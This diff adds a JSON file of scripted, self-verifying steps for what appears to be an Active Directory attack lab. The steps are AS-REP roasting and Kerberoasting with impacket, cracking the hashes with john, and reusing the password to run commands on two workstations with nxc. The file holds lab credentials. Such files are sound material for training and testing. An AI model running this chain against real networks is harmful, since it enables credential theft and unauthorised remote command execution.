@@ -1,0 +1,67 @@
+{
+  "steps": [
+    {
+      "title": "AS-REP roasting: ask for data encrypted with the password of svc-scan",
+      "on_node": "kali",
+      "command": "rm -f /tmp/asrep.txt /tmp/tgs.txt; impacket-GetNPUsers -dc-ip 192.168.56.10 -no-pass labforge.local/svc-scan -format john -outputfile /tmp/asrep.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -q krb5asrep /tmp/asrep.txt"
+      }
+    },
+    {
+      "title": "Crack it",
+      "on_node": "kali",
+      "command": "john --wordlist=/usr/share/wordlists/rockyou.txt --format=krb5asrep /tmp/asrep.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "john --show --format=krb5asrep /tmp/asrep.txt | grep -q ':Welcome1'"
+      }
+    },
+    {
+      "title": "Kerberoasting: as alice, ask for a ticket to the service of svc-sql",
+      "on_node": "kali",
+      "command": "impacket-GetUserSPNs -dc-ip 192.168.56.10 'labforge.local/alice:Summer2025!' -request -outputfile /tmp/tgs.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -q 'krb5tgs.*svc-sql' /tmp/tgs.txt"
+      }
+    },
+    {
+      "title": "Crack it too",
+      "on_node": "kali",
+      "command": "john --wordlist=/usr/share/wordlists/rockyou.txt --format=krb5tgs /tmp/tgs.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "john --show --format=krb5tgs /tmp/tgs.txt | grep -q ':Football1'"
+      }
+    },
+    {
+      "title": "Password reuse: the same password opens the account of the IT administrator",
+      "on_node": "kali",
+      "command": "nxc smb 192.168.56.20 192.168.56.21 -d labforge.local -u it-admin -p Football1 | tee /tmp/reuse.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "[ $(grep -c Pwn3d /tmp/reuse.txt) -eq 2 ]"
+      }
+    },
+    {
+      "title": "Run a command on both computers as that administrator",
+      "on_node": "kali",
+      "command": "nxc smb 192.168.56.20 192.168.56.21 -d labforge.local -u it-admin -p Football1 -x hostname | tee /tmp/run.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "[ $(grep -cE ' (WKS01|WKS02)[[:space:]]*$' /tmp/run.txt) -ge 2 ]"
+      }
+    }
+  ],
+  "break": {
+    "stop": "DC01"
+  }
+}
